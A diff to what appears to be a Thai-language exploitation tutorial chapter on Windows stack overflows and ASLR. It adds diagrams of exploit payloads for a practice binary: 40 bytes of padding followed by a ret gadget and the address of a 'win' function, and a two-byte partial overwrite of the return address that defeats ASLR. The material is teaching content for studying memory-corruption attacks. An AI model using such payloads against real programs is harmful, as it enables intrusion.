@@ -173,6 +173,13 @@ $payload += [BitConverter]::GetBytes([Int64]$win)
 C:\pwn\aslr.exe C:\pwn\aslr.bin
 ```
 
+```payload title="aslr.bin"
+mark: 40 = return address
+"A" * 40 | padding #dim
+p64(base + 0x1078) | `ret` #gold
+p64(base + 0x1000) | `win` #red
+```
+
 > [!NOTE]
 > ผมให้ `cmd` เขียน output ลงไฟล์ก่อนแล้วค่อยอ่านเป็น bytes ครับ เพราะถ้าให้ PowerShell รับ output ตรง ๆ มันจะพยายามแปลงเป็นตัวอักษร แล้ว byte แปลก ๆ ใน address ของเราจะเพี้ยนหมด \
 > ส่วน `ret` ที่คั่นไว้ก่อน `win` ก็เหตุผลเดิมจากบท [ROP](/pwnbook/windows/stack-based/rop/) ครับ คือจัด Stack ให้ตรง 16 bytes (gadget ตัวนี้ผมยืม `ret` ท้าย `greet` มาใช้ และ ก็ต้องคิดจาก Base เหมือนกัน)
@@ -197,10 +204,20 @@ win                        = 0x00007ff6308a1000
 
 แล้วเราเป็น little endian ครับ 2 bytes ล่างคือ 2 bytes **แรก** ที่ overflow ไปถึง เพราะฉะนั้นแล้วเราเขียนทับแค่ 2 bytes นั้นแล้วหยุด ส่วนที่เหลือปล่อยให้เป็นค่าเดิมที่ `ASLR` สุ่มไว้ให้ ก็จะได้ address ที่ถูกต้องเอง!
 
-```stack title="เขียนทับแค่ 2 bytes"
-* rsp+0x20 | "A" x 40 | padding
-! rsp+0x48 | 04 10 | เราเขียนแค่นี้
-+ rsp+0x4a | 8a 30 f6 7f 00 00 | ของเดิม ไม่ได้แตะ
+```payload title="partial.bin"
+mark: 40 = return address
+"A" * 40 | padding #dim
+04 10 | เราเขียนแค่ 2 bytes นี้ #red
+```
+
+```memory
+id: partial
+title: Return Address บน Stack
+caption: ของเดิมคือ `main+0xac` = `0x00007ff6308a112c` เก็บแบบ little endian
+[Return Address] bytes
+ret | 2c 11 8a 30 f6 7f 00 00
+--- เราเขียนทับแค่ 2 bytes แรก ส่วนอีก 6 bytes เป็นของเดิมที่ `ASLR` สุ่มไว้ให้
+ret = 04 10 8a 30 f6 7f 00 00 #red
 ```
 
 > [!IMPORTANT] ทำไมบน Windows ถึงแม่น 100% ?
